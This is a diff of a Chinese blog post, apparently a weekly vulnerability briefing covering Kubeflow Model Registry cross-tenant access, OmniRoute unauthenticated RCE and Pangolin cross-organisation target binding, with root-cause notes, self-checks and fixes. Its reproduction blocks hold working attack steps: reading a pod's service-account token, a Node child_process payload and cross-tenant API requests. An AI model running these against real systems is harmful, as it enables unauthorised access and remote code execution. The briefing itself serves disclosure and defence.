@@ -22,15 +22,15 @@
     var CONFIG = {"hostname":"xioku.top","root":"/","scheme":"Muse","version":"7.8.0","exturl":false,"sidebar":{"position":"left","display":"post","padding":18,"offset":12,"onmobile":false},"copycode":{"enable":false,"show_result":false,"style":null},"back2top":{"enable":true,"sidebar":true,"scrollpercent":true},"bookmark":{"enable":false,"color":"#222","save":"auto"},"fancybox":false,"mediumzoom":true,"lazyload":true,"pangu":false,"comments":{"style":"tabs","active":null,"storage":true,"lazyload":false,"nav":null},"algolia":{"hits":{"per_page":10},"labels":{"input_placeholder":"Search for Posts","hits_empty":"We didn't find any results for the search: ${query}","hits_stats":"${hits} results found in ${time} ms"}},"localsearch":{"enable":true,"trigger":"auto","top_n_per_article":1,"unescape":false,"preload":false},"motion":{"enable":true,"async":false,"transition":{"post_block":"fadeIn","post_header":"slideDownIn","post_body":"slideDownIn","coll_header":"slideLeftIn","sidebar":"slideUpIn"}},"path":"search.xml"};
   </script>
 
-  <meta name="description" content="2026 年 12 月 11 日 | 数据来源：CISA KEV（2026.12.10 版）、NVD、GitHub Advisory Database 本期只收录两类：有公开 PoC &#x2F; 作者复现流程的，或已确认在野利用的。其余高分但无技术细节的放在第四节一笔带过。">
+  <meta name="description" content="这周值得动手的有两条，都能在自建环境里复现；另外几条已经在野利用，但没有公开 PoC。数据来自 CISA KEV 12 月 10 日版、NVD 和 GitHub Advisory Database。">
 <meta property="og:type" content="article">
-<meta property="og:title" content="漏洞简报（2026-12-11）：Kubeflow 9.9 跨租户、OmniRoute 未认证 RCE，附复现步骤">
+<meta property="og:title" content="漏洞简报（2026-12-11）：Kubeflow 跨租户越权与 OmniRoute 未认证 RCE">
 <meta property="og:url" content="https://xioku.top/2026/12/11/%E6%BC%8F%E6%B4%9E%E7%AE%80%E6%8A%A5/index.html">
 <meta property="og:site_name" content="xiokuの小さな世界">
-<meta property="og:description" content="2026 年 12 月 11 日 | 数据来源：CISA KEV（2026.12.10 版）、NVD、GitHub Advisory Database 本期只收录两类：有公开 PoC &#x2F; 作者复现流程的，或已确认在野利用的。其余高分但无技术细节的放在第四节一笔带过。">
+<meta property="og:description" content="这周值得动手的有两条，都能在自建环境里复现；另外几条已经在野利用，但没有公开 PoC。数据来自 CISA KEV 12 月 10 日版、NVD 和 GitHub Advisory Database。">
 <meta property="og:locale" content="zh_CN">
 <meta property="article:published_time" content="2026-12-11T11:10:00.000Z">
-<meta property="article:modified_time" content="2026-12-11T10:51:30.556Z">
+<meta property="article:modified_time" content="2026-12-11T10:59:45.394Z">
 <meta property="article:author" content="Xioku">
 <meta property="article:tag" content="CVE">
 <meta property="article:tag" content="漏洞">
@@ -53,7 +53,7 @@
   };
 </script>
 
-  <title>漏洞简报（2026-12-11）：Kubeflow 9.9 跨租户、OmniRoute 未认证 RCE，附复现步骤 | xiokuの小さな世界</title>
+  <title>漏洞简报（2026-12-11）：Kubeflow 跨租户越权与 OmniRoute 未认证 RCE | xiokuの小さな世界</title>
   
 
 
@@ -256,7 +256,7 @@
     </span>
       <header class="post-header">
         <h1 class="post-title" itemprop="name headline">
-          漏洞简报（2026-12-11）：Kubeflow 9.9 跨租户、OmniRoute 未认证 RCE，附复现步骤
+          漏洞简报（2026-12-11）：Kubeflow 跨租户越权与 OmniRoute 未认证 RCE
         </h1>
 
         <div class="post-meta">
@@ -267,7 +267,7 @@
               <span class="post-meta-item-text">发表于</span>
               
 
-              <time title="创建时间：2026-12-11 19:10:00 / 修改时间：18:51:30" itemprop="dateCreated datePublished" datetime="2026-12-11T19:10:00+08:00">2026-12-11</time>
+              <time title="创建时间：2026-12-11 19:10:00 / 修改时间：18:59:45" itemprop="dateCreated datePublished" datetime="2026-12-11T19:10:00+08:00">2026-12-11</time>
             </span>
             <span class="post-meta-item">
               <span class="post-meta-item-icon">
@@ -297,117 +297,75 @@
     <div class="post-body" itemprop="articleBody">
 
       
-        <blockquote>
-<p><strong>2026 年 12 月 11 日</strong> | 数据来源：CISA KEV（2026.12.10 版）、NVD、GitHub Advisory Database</p>
-<p>本期只收录两类：<strong>有公开 PoC &#x2F; 作者复现流程</strong>的，或<strong>已确认在野利用</strong>的。其余高分但无技术细节的放在第四节一笔带过。</p>
-</blockquote>
+        <p>这周值得动手的有两条，都能在自建环境里复现；另外几条已经在野利用，但没有公开 PoC。数据来自 CISA KEV 12 月 10 日版、NVD 和 GitHub Advisory Database。</p>
 <span id="more"></span>
 
-<h2 id="一、Kubeflow-Model-Registry：跨租户读写模型仓库（9-9）"><a href="#一、Kubeflow-Model-Registry：跨租户读写模型仓库（9-9）" class="headerlink" title="一、Kubeflow Model Registry：跨租户读写模型仓库（9.9）"></a>一、Kubeflow Model Registry：跨租户读写模型仓库（9.9）</h2><blockquote>
-<p>GHSA-r7g8-78wq-m666 &#x2F; CVE-2026-63631 · 修复：<code>kubeflow/hub</code> 0.3.11</p>
-</blockquote>
-<h3 id="为什么危险"><a href="#为什么危险" class="headerlink" title="为什么危险"></a>为什么危险</h3><p>Model Registry 服务端<strong>自己不做任何认证</strong>（只用 CORS 白名单），多租户隔离完全依赖 mesh；而随包发的 Istio 策略里有一条”只要带 <code>Authorization</code> 头、且不带 <code>kubeflow-userid</code> 就放行”的规则，且没有 <code>RequestAuthentication</code> 去校验 token。Istio 的 ALLOW 是<strong>叠加</strong>的，这条宽松规则直接盖过了原本”仅 owner 可访问”的基线。</p>
-<p>后果不是普通的信息泄露，而是<strong>供应链投毒</strong>：ModelArtifact 的 URI 被改掉后，KServe 这类推理运行时按 URI 拉模型，等于”别人生产环境跑什么模型由攻击者决定”。</p>
-<h3 id="前置条件"><a href="#前置条件" class="headerlink" title="前置条件"></a>前置条件</h3><ul>
-<li>目标集群用 <code>options/istio</code> 的清单部署了 Model Registry，且启用了 sidecar 注入</li>
-<li>攻击者能在这套 mesh 里跑一个 Pod（任意命名空间，用自己的 SA token 即可）</li>
-<li>不需要受害者命名空间的任何凭据，也不需要 K8s API 权限</li>
-</ul>
-<h3 id="复现步骤"><a href="#复现步骤" class="headerlink" title="复现步骤"></a>复现步骤</h3><p>以下均为<strong>只读验证</strong>，不要对非授权环境执行写操作。</p>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 1) 在另一个租户命名空间起一个带 sidecar 的 Pod（该 ns 需 istio-injection=enabled）</span></span><br><span class="line">kubectl -n kf-mallory run pwn --image=curlimages/curl --restart=Never -- <span class="built_in">sleep</span> 3600</span><br><span class="line"></span><br><span class="line"><span class="comment"># 2) 取自己的 ServiceAccount token（每个 Pod 默认都有）</span></span><br><span class="line">TOKEN=$(kubectl -n kf-mallory <span class="built_in">exec</span> pwn -- <span class="built_in">cat</span> /var/run/secrets/kubernetes.io/serviceaccount/token)</span><br><span class="line"></span><br><span class="line"><span class="comment"># 3) 带上自己的 token，但故意不带 kubeflow-userid 头，打受害者的 Model Registry</span></span><br><span class="line">kubectl -n kf-mallory <span class="built_in">exec</span> pwn -- \</span><br><span class="line">  curl -s -o /dev/null -w <span class="string">&#x27;%&#123;http_code&#125;\n&#x27;</span> \</span><br><span class="line">  -H <span class="string">&quot;Authorization: Bearer <span class="variable">$TOKEN</span>&quot;</span> \</span><br><span class="line">  http://model-registry-service.kf-alice.svc.cluster.local:8080/api/model_registry/v1alpha3/registered_models</span><br></pre></td></tr></table></figure>
+<h2 id="一、Kubeflow-Model-Registry-跨租户读写（CVE-2026-63631，9-9）"><a href="#一、Kubeflow-Model-Registry-跨租户读写（CVE-2026-63631，9-9）" class="headerlink" title="一、Kubeflow Model Registry 跨租户读写（CVE-2026-63631，9.9）"></a>一、Kubeflow Model Registry 跨租户读写（CVE-2026-63631，9.9）</h2><p>对应 GHSA-r7g8-78wq-m666，修复版本是 <code>kubeflow/hub</code> 0.3.11。</p>
+<h3 id="问题"><a href="#问题" class="headerlink" title="问题"></a>问题</h3><p>Model Registry 服务端不做认证，只留了一个 CORS 白名单。租户隔离交给 Istio，但随包发的策略里有一条规则：请求只要带 <code>Authorization</code> 头、且不带 <code>kubeflow-userid</code>，就放行。这条规则没有限制调用方 principal 和命名空间，项目也没有下发 <code>RequestAuthentication</code>，token 实际上不会被校验。</p>
+<p>Istio 的 ALLOW 策略是叠加的，只要有一条匹配就放行。于是这条规则反而盖过了原本“仅 owner 可访问”的基线。每个 Pod 默认挂着自己的 SA token，任意租户的 Pod 都满足条件。</p>
+<p>所以不是服务被攻破，是授权策略写宽了，把租户边界让开了。</p>
+<h3 id="复现"><a href="#复现" class="headerlink" title="复现"></a>复现</h3><p>前提是目标用 <code>options/istio</code> 部署，命名空间开了 sidecar 注入。攻击者只需要在另一个命名空间有一个 Pod，用这个 Pod 自带的 token。</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line">kubectl -n kf-mallory run pwn --image=curlimages/curl --restart=Never -- <span class="built_in">sleep</span> 3600</span><br><span class="line">TOKEN=$(kubectl -n kf-mallory <span class="built_in">exec</span> pwn -- <span class="built_in">cat</span> /var/run/secrets/kubernetes.io/serviceaccount/token)</span><br><span class="line"></span><br><span class="line">kubectl -n kf-mallory <span class="built_in">exec</span> pwn -- curl -s -o /dev/null -w <span class="string">&#x27;%&#123;http_code&#125;\n&#x27;</span> \</span><br><span class="line">  -H <span class="string">&quot;Authorization: Bearer <span class="variable">$TOKEN</span>&quot;</span> \</span><br><span class="line">  http://model-registry-service.kf-alice.svc.cluster.local:8080/api/model_registry/v1alpha3/registered_models</span><br></pre></td></tr></table></figure>
 
-<p>返回 <strong>200</strong> 且能读到受害者的模型列表，即为命中。对照组同样说明问题：</p>
-<ul>
-<li>带 token + 带 <code>kubeflow-userid</code> → 403（防伪造那层是生效的）</li>
-<li>不带 <code>Authorization</code> → 403</li>
-<li>删掉 model-registry 那条策略、只留全局 deny-all + owner-only → 403</li>
-</ul>
-<h3 id="危害验证（只读）"><a href="#危害验证（只读）" class="headerlink" title="危害验证（只读）"></a>危害验证（只读）</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 读模型元数据与存储位置</span></span><br><span class="line">curl -s -H <span class="string">&quot;Authorization: Bearer <span class="variable">$TOKEN</span>&quot;</span> \</span><br><span class="line">  http://model-registry-service.kf-alice.svc.cluster.local:8080/api/model_registry/v1alpha3/registered_models</span><br><span class="line"></span><br><span class="line"><span class="comment"># 读某个 artifact 的 URI（会暴露 S3/OSS 路径）</span></span><br><span class="line">curl -s -H <span class="string">&quot;Authorization: Bearer <span class="variable">$TOKEN</span>&quot;</span> \</span><br><span class="line">  http://model-registry-service.kf-alice.svc.cluster.local:8080/api/model_registry/v1alpha3/model_versions/2/artifacts</span><br></pre></td></tr></table></figure>
-
-<p>写操作（<code>PATCH .../model_artifacts/1</code> 改 <code>uri</code>、<code>PATCH .../registered_models/1</code> 改 <code>state=ARCHIVED</code>）在作者环境里均返回 200，<strong>这里不贴可执行 payload</strong>，自查时只做读即可判断是否中招。</p>
+<p>返回 200 并能列出 kf-alice 的模型，就说明打通了。几组对照能把原因说清楚：带上 <code>kubeflow-userid</code> 头返回 403；完全不带 <code>Authorization</code> 也是 403；把 model-registry 那条策略删掉、只留全局 deny-all 和 owner-only，同样返回 403。放行完全来自这条策略。</p>
+<p>读接口已经能看到模型名、版本和 artifact 的存储路径。写接口在作者的复现里也返回 200：改 artifact 的 <code>uri</code>，或者把 <code>registered_models</code> 的 <code>state</code> 改成 <code>ARCHIVED</code>。前者的影响更大，KServe 这类运行时按 URI 取模型，改掉 URI 等于让受害者的推理服务加载攻击者指定的模型。这部分没有再贴可执行请求，自查时读一次就够判断。</p>
 <h3 id="自查"><a href="#自查" class="headerlink" title="自查"></a>自查</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">kubectl get authorizationpolicy -A | grep -i model-registry</span><br><span class="line">kubectl get authorizationpolicy -n &lt;profile&gt; model-registry-service -o yaml \</span><br><span class="line">  | grep -nE <span class="string">&#x27;values|notValues|principals|namespaces&#x27;</span></span><br></pre></td></tr></table></figure>
 
-<p>特征：<code>values: [&quot;*&quot;]</code> + <code>notValues: [&quot;*&quot;]</code>，且 <code>from:</code> 里没有 <code>principals</code> &#x2F; <code>namespaces</code>。</p>
-<h3 id="修复"><a href="#修复" class="headerlink" title="修复"></a>修复</h3><p>升级到 0.3.11；同时按官方建议：策略限定 principal + namespace、补 <code>RequestAuthentication</code>、服务端加应用层授权、下发 default-deny <code>NetworkPolicy</code>。</p>
-<hr>
-<h2 id="二、OmniRoute-api-acp-agents-未认证命令执行（9-8-9-5）"><a href="#二、OmniRoute-api-acp-agents-未认证命令执行（9-8-9-5）" class="headerlink" title="二、OmniRoute /api/acp/agents 未认证命令执行（9.8 &#x2F; 9.5）"></a>二、OmniRoute <code>/api/acp/agents</code> 未认证命令执行（9.8 &#x2F; 9.5）</h2><blockquote>
-<p>CVE-2026-149132（9.8）&#x2F; CVE-2026-88062（9.5）· 修复：3.8.52</p>
-</blockquote>
-<h3 id="关键点"><a href="#关键点" class="headerlink" title="关键点"></a>关键点</h3><p><code>POST /api/acp/agents</code> 允许提交 <code>binary</code> 与 <code>versionCommand</code>，唯一的校验是”<code>versionCommand</code> 的第一个 token 要等于 <code>binary</code>“——而 <code>binary</code> 也是攻击者可控的，等于没校验。保存后同一请求会触发 <code>refreshAgentCache()</code> → <code>detectAgent()</code> → <code>execFileSync(command, args)</code>，于是 <code>binary=&quot;node&quot;</code> + <code>versionCommand=&quot;node -e ...&quot;</code> 直接执行任意 Node 代码。</p>
-<p>更糟的是 <code>/api/acp/</code> 既不在 <code>LOCAL_ONLY_API_PREFIXES</code> 也不在 <code>SPAWN_CAPABLE_PREFIXES</code> 里，绕过了”只能本地调用”的兜底；当实例 <code>requireLogin=false</code>（或全新实例还没设管理密码的 bootstrap 窗口）时，<strong>匿名请求即可 RCE</strong>。默认 <code>requireLogin=true</code> 且有管理密码时，退化为认证后 RCE。</p>
-<h3 id="复现步骤（作者公开的流程）"><a href="#复现步骤（作者公开的流程）" class="headerlink" title="复现步骤（作者公开的流程）"></a>复现步骤（作者公开的流程）</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 1) 起一个测试实例</span></span><br><span class="line">JWT=$(openssl rand -<span class="built_in">base64</span> 48); AKS=$(openssl rand -hex 32)</span><br><span class="line">docker network create omniroute-poc-net</span><br><span class="line">docker run -d --name omniroute-poc-redis --network omniroute-poc-net redis:7-alpine</span><br><span class="line">docker run -d --name omniroute-poc --network omniroute-poc-net \</span><br><span class="line">  -p 20128:20128 -p 20129:20129 \</span><br><span class="line">  -e JWT_SECRET=<span class="string">&quot;<span class="variable">$JWT</span>&quot;</span> -e API_KEY_SECRET=<span class="string">&quot;<span class="variable">$AKS</span>&quot;</span> \</span><br><span class="line">  -e REDIS_URL=<span class="string">&quot;redis://omniroute-poc-redis:6379&quot;</span> \</span><br><span class="line">  diegosouzapw/omniroute:latest</span><br><span class="line"></span><br><span class="line"><span class="keyword">until</span> curl -sf http://localhost:20128/api/health &gt;/dev/null 2&gt;&amp;1; <span class="keyword">do</span> <span class="built_in">sleep</span> 2; <span class="keyword">done</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 2) 模拟&quot;关闭登录&quot;的自托管实例</span></span><br><span class="line">curl -s -X POST http://localhost:20128/api/settings/require-login \</span><br><span class="line">  -H <span class="string">&#x27;content-type: application/json&#x27;</span> -d <span class="string">&#x27;&#123;&quot;requireLogin&quot;:false&#125;&#x27;</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 3) 匿名触发命令执行（不带任何 cookie / Bearer）</span></span><br><span class="line">curl -s -X POST http://localhost:20128/api/acp/agents \</span><br><span class="line">  -H <span class="string">&#x27;content-type: application/json&#x27;</span> \</span><br><span class="line">  -d <span class="string">&#x27;&#123;</span></span><br><span class="line"><span class="string">    &quot;id&quot;:&quot;anonrce&quot;,&quot;name&quot;:&quot;anonrce&quot;,&quot;binary&quot;:&quot;node&quot;,&quot;protocol&quot;:&quot;stdio&quot;,</span></span><br><span class="line"><span class="string">    &quot;versionCommand&quot;:&quot;node -e \&quot;require(&#x27;</span><span class="string">&quot;&#x27;&quot;</span><span class="string">&#x27;fs&#x27;</span><span class="string">&quot;&#x27;&quot;</span><span class="string">&#x27;).writeFileSync(&#x27;</span><span class="string">&quot;&#x27;&quot;</span><span class="string">&#x27;/app/data/UNAUTH_RCE_PROOF.txt&#x27;</span><span class="string">&quot;&#x27;&quot;</span><span class="string">&#x27;,require(&#x27;</span><span class="string">&quot;&#x27;&quot;</span><span class="string">&#x27;child_process&#x27;</span><span class="string">&quot;&#x27;&quot;</span><span class="string">&#x27;).execSync(&#x27;</span><span class="string">&quot;&#x27;&quot;</span><span class="string">&#x27;id&#x27;</span><span class="string">&quot;&#x27;&quot;</span><span class="string">&#x27;).toString()+require(&#x27;</span><span class="string">&quot;&#x27;&quot;</span><span class="string">&#x27;child_process&#x27;</span><span class="string">&quot;&#x27;&quot;</span><span class="string">&#x27;).execSync(&#x27;</span><span class="string">&quot;&#x27;&quot;</span><span class="string">&#x27;uname -a&#x27;</span><span class="string">&quot;&#x27;&quot;</span><span class="string">&#x27;).toString())\&quot;&quot;</span></span><br><span class="line"><span class="string">  &#125;&#x27;</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 4) 验证：容器内能读到命令输出</span></span><br><span class="line">docker <span class="built_in">exec</span> omniroute-poc <span class="built_in">cat</span> /app/data/UNAUTH_RCE_PROOF.txt</span><br></pre></td></tr></table></figure>
+<p>看到 <code>values: [&quot;*&quot;]</code> 和 <code>notValues: [&quot;*&quot;]</code>，而 <code>from</code> 里没有 <code>principals</code> 或 <code>namespaces</code>，基本就是这套配置。再从一个无关命名空间的 Pod 发一次上面的请求，返回 200 即中。</p>
+<h3 id="修复"><a href="#修复" class="headerlink" title="修复"></a>修复</h3><p>升到 0.3.11。策略按 principal + namespace 收紧，补 <code>RequestAuthentication</code>，服务端自己加一层授权，再给核心服务下发 default-deny 的 <code>NetworkPolicy</code>。只做其中一项意义不大，尤其是只改策略、应用层仍然零认证时，换一套 mesh 配置问题会再来一次。</p>
+<h2 id="二、OmniRoute-自定义-agent-命令执行（CVE-2026-149132-CVE-2026-88062，9-8-9-5）"><a href="#二、OmniRoute-自定义-agent-命令执行（CVE-2026-149132-CVE-2026-88062，9-8-9-5）" class="headerlink" title="二、OmniRoute 自定义 agent 命令执行（CVE-2026-149132 &#x2F; CVE-2026-88062，9.8 &#x2F; 9.5）"></a>二、OmniRoute 自定义 agent 命令执行（CVE-2026-149132 &#x2F; CVE-2026-88062，9.8 &#x2F; 9.5）</h2><p>修复 3.8.52，入口是 <code>POST /api/acp/agents</code>。</p>
+<p>提交自定义 agent 时，<code>binary</code> 和 <code>versionCommand</code> 都由调用方决定。服务端会检查 <code>versionCommand</code> 的第一个 token 是不是等于 <code>binary</code>，看起来像在限制“只能用配置的二进制”，但 <code>binary</code> 本身也可控，这条检查等于没有。保存后同一个请求会触发 <code>refreshAgentCache()</code>，最终走到 <code>execFileSync(command, args)</code>，于是 <code>binary</code> 填 <code>node</code>、<code>versionCommand</code> 填 <code>node -e ...</code> 就能执行任意 JS。</p>
+<p>还有一层：<code>/api/acp/</code> 不在 <code>LOCAL_ONLY_API_PREFIXES</code>，也不在 <code>SPAWN_CAPABLE_PREFIXES</code>，绕过了“只允许本地调用”的限制。当实例 <code>requireLogin=false</code>，或者全新实例还没设置管理密码时，匿名请求就能打。默认配置（<code>requireLogin=true</code> 且有管理密码）下需要管理会话或管理级 API key，属于认证后 RCE。</p>
+<h3 id="复现-1"><a href="#复现-1" class="headerlink" title="复现"></a>复现</h3><p>作者给的是 Docker 环境加一条 curl，只执行 <code>id</code>，把输出写进容器里的文件。</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br></pre></td><td class="code"><pre><span class="line">JWT=$(openssl rand -<span class="built_in">base64</span> 48); AKS=$(openssl rand -hex 32)</span><br><span class="line">docker network create omniroute-poc-net</span><br><span class="line">docker run -d --name omniroute-poc-redis --network omniroute-poc-net redis:7-alpine</span><br><span class="line">docker run -d --name omniroute-poc --network omniroute-poc-net \</span><br><span class="line">  -p 20128:20128 -p 20129:20129 \</span><br><span class="line">  -e JWT_SECRET=<span class="string">&quot;<span class="variable">$JWT</span>&quot;</span> -e API_KEY_SECRET=<span class="string">&quot;<span class="variable">$AKS</span>&quot;</span> \</span><br><span class="line">  -e REDIS_URL=<span class="string">&quot;redis://omniroute-poc-redis:6379&quot;</span> \</span><br><span class="line">  diegosouzapw/omniroute:latest</span><br><span class="line"></span><br><span class="line"><span class="keyword">until</span> curl -sf http://localhost:20128/api/health &gt;/dev/null 2&gt;&amp;1; <span class="keyword">do</span> <span class="built_in">sleep</span> 2; <span class="keyword">done</span></span><br><span class="line"></span><br><span class="line">curl -s -X POST http://localhost:20128/api/settings/require-login \</span><br><span class="line">  -H <span class="string">&#x27;content-type: application/json&#x27;</span> -d <span class="string">&#x27;&#123;&quot;requireLogin&quot;:false&#125;&#x27;</span></span><br><span class="line"></span><br><span class="line">curl -s -X POST http://localhost:20128/api/acp/agents \</span><br><span class="line">  -H <span class="string">&#x27;content-type: application/json&#x27;</span> \</span><br><span class="line">  -d <span class="string">&#x27;&#123;&quot;id&quot;:&quot;anonrce&quot;,&quot;name&quot;:&quot;anonrce&quot;,&quot;binary&quot;:&quot;node&quot;,&quot;protocol&quot;:&quot;stdio&quot;,&quot;versionCommand&quot;:&quot;node -e \&quot;require(&#x27;</span><span class="string">&quot;&#x27;&quot;</span><span class="string">&#x27;fs&#x27;</span><span class="string">&quot;&#x27;&quot;</span><span class="string">&#x27;).writeFileSync(&#x27;</span><span class="string">&quot;&#x27;&quot;</span><span class="string">&#x27;/app/data/UNAUTH_RCE_PROOF.txt&#x27;</span><span class="string">&quot;&#x27;&quot;</span><span class="string">&#x27;,require(&#x27;</span><span class="string">&quot;&#x27;&quot;</span><span class="string">&#x27;child_process&#x27;</span><span class="string">&quot;&#x27;&quot;</span><span class="string">&#x27;).execSync(&#x27;</span><span class="string">&quot;&#x27;&quot;</span><span class="string">&#x27;id&#x27;</span><span class="string">&quot;&#x27;&quot;</span><span class="string">&#x27;).toString())\&quot;&quot;&#125;&#x27;</span></span><br><span class="line"></span><br><span class="line">docker <span class="built_in">exec</span> omniroute-poc <span class="built_in">cat</span> /app/data/UNAUTH_RCE_PROOF.txt</span><br></pre></td></tr></table></figure>
 
-<p>预期输出形如 <code>uid=1000(node) ...</code> + <code>Linux ...</code>，证明这条匿名 HTTP 请求在容器里执行了 <code>id</code> &#x2F; <code>uname -a</code>。</p>
-<h3 id="修复-1"><a href="#修复-1" class="headerlink" title="修复"></a>修复</h3><p>升级到 3.8.52+；不要以 <code>requireLogin=false</code> 暴露到公网；在反代层限制 <code>/api/acp/</code> 只允许内网访问；给 ACP 的 <code>binary</code> 加可执行白名单。</p>
-<hr>
-<h2 id="三、Pangolin-跨组织-target-绑定，借受害者隧道打内网（9-3–9-6）"><a href="#三、Pangolin-跨组织-target-绑定，借受害者隧道打内网（9-3–9-6）" class="headerlink" title="三、Pangolin 跨组织 target 绑定，借受害者隧道打内网（9.3–9.6）"></a>三、Pangolin 跨组织 target 绑定，借受害者隧道打内网（9.3–9.6）</h2><blockquote>
-<p>CVE-2026-149967 · 修复：1.27.0</p>
-</blockquote>
-<p>Pangolin 的 <code>PUT /v1/resource/:resourceId/target</code> 在创建&#x2F;更新 target 时，<strong>不校验传入的 site 是否属于该资源所在组织</strong>。持有”可创建 target”API key 的攻击者，可以把<strong>自己组织</strong>的资源绑定到<strong>受害者组织</strong>的 site 上，之后通过自己的隧道访问该资源时，流量实际走的是受害者那边的隧道——相当于把受害者的内网当跳板。</p>
-<h3 id="前置条件-1"><a href="#前置条件-1" class="headerlink" title="前置条件"></a>前置条件</h3><ul>
-<li>目标 Pangolin 为多组织部署（SaaS 或自建多租户）</li>
-<li>攻击者拥有一个普通组织账号，且其 API key 具备 target 创建权限</li>
-<li>受害者组织有一个已上线的 site（名称&#x2F;ID 可从面板或接口枚举）</li>
-</ul>
-<h3 id="复现思路"><a href="#复现思路" class="headerlink" title="复现思路"></a>复现思路</h3><ol>
-<li>建两个组织 A（受害者）、B（攻击者），各自创建 site；</li>
-<li>用 B 的 API key 调 <code>PUT /v1/resource/&lt;B的资源ID&gt;/target</code>，body 里的 <code>siteId</code> 填 <strong>A 的 site ID</strong>；</li>
-<li>接口返回成功而非 403，说明归属校验缺失；</li>
-<li>在 B 的组织里访问该资源（或直接用 B 的隧道客户端），请求会被转发到 A 的 site，从而触达 A 内网服务。</li>
-</ol>
+<p>第二条 curl 里没有 cookie，也没有 Bearer。最后能读到 <code>uid=...</code> 就说明执行成功。作者的 payload 还会多跑一条 <code>uname -a</code> 一并写进文件，我这里只留了 <code>id</code>，少一层引号。</p>
+<p>修复：升级 3.8.52；不要把 <code>requireLogin=false</code> 的实例放到公网；在反向代理层把 <code>/api/acp/</code> 限制为内网访问；<code>binary</code> 加可执行白名单。最后一条是治本，前两条只是缩小入口。</p>
+<h2 id="三、Pangolin-跨组织-target-绑定（CVE-2026-149967，9-3–9-6）"><a href="#三、Pangolin-跨组织-target-绑定（CVE-2026-149967，9-3–9-6）" class="headerlink" title="三、Pangolin 跨组织 target 绑定（CVE-2026-149967，9.3–9.6）"></a>三、Pangolin 跨组织 target 绑定（CVE-2026-149967，9.3–9.6）</h2><p>修复 1.27.0。问题在 <code>PUT /v1/resource/:resourceId/target</code>：创建或更新 target 时没有校验传入的 site 属于资源所在组织。</p>
+<p>多组织部署下，攻击者只要有一个带 target 创建权限的 API key，就能把自己组织的资源绑到另一个组织的 site 上。之后访问这个资源，流量会走受害者那边的隧道，等于用受害者的内网当跳板。</p>
+<p>复现需要两个组织、各一个 site。用 B 组织的 key 调接口，<code>siteId</code> 填 A 组织的：</p>
 <figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">curl -s -X PUT <span class="string">&quot;https://&lt;pangolin&gt;/v1/resource/&lt;B_RESOURCE_ID&gt;/target&quot;</span> \</span><br><span class="line">  -H <span class="string">&quot;Authorization: Bearer &lt;B_API_KEY&gt;&quot;</span> \</span><br><span class="line">  -H <span class="string">&#x27;content-type: application/json&#x27;</span> \</span><br><span class="line">  -d <span class="string">&#x27;&#123;&quot;siteId&quot;:&quot;&lt;A_SITE_ID&gt;&quot;&#125;&#x27;</span></span><br></pre></td></tr></table></figure>
 
-<blockquote>
-<p>这一条是<strong>攻击路径复现</strong>，不是逐字节可用的 PoC：字段名以目标版本 OpenAPI 为准，作者报告里未公开完整请求体。</p>
-</blockquote>
-<h3 id="修复-2"><a href="#修复-2" class="headerlink" title="修复"></a>修复</h3><p>升级 1.27.0；审计现有 resource&#x2F;target 绑定，看有没有跨组织关联；给 target 创建接口补”site 属于当前组织”的校验。</p>
-<hr>
-<h2 id="四、已确认在野利用，但没有公开-PoC"><a href="#四、已确认在野利用，但没有公开-PoC" class="headerlink" title="四、已确认在野利用，但没有公开 PoC"></a>四、已确认在野利用，但没有公开 PoC</h2><table>
+<p>返回成功而不是 403，就说明归属校验缺失。这一步是攻击路径，不是逐字节的 PoC：字段名以目标版本 OpenAPI 为准，作者报告里没公开完整请求体。</p>
+<p>修复：升级 1.27.0，审计现有 resource&#x2F;target 绑定有没有跨组织关联，target 创建接口补上 site 归属校验。</p>
+<h2 id="四、已经在打的几个"><a href="#四、已经在打的几个" class="headerlink" title="四、已经在打的几个"></a>四、已经在打的几个</h2><p>这几条没有公开 PoC，但已经有利用证据。对它们来说，能不能复现不重要，先确认有没有被打。</p>
+<table>
 <thead>
 <tr>
 <th>漏洞</th>
 <th>组件</th>
-<th>关键信息</th>
+<th>情况</th>
 </tr>
 </thead>
 <tbody><tr>
-<td>CVE-2026-136858（9.1）</td>
+<td>CVE-2026-136858</td>
 <td>JetBrains TeamCity On-Premises</td>
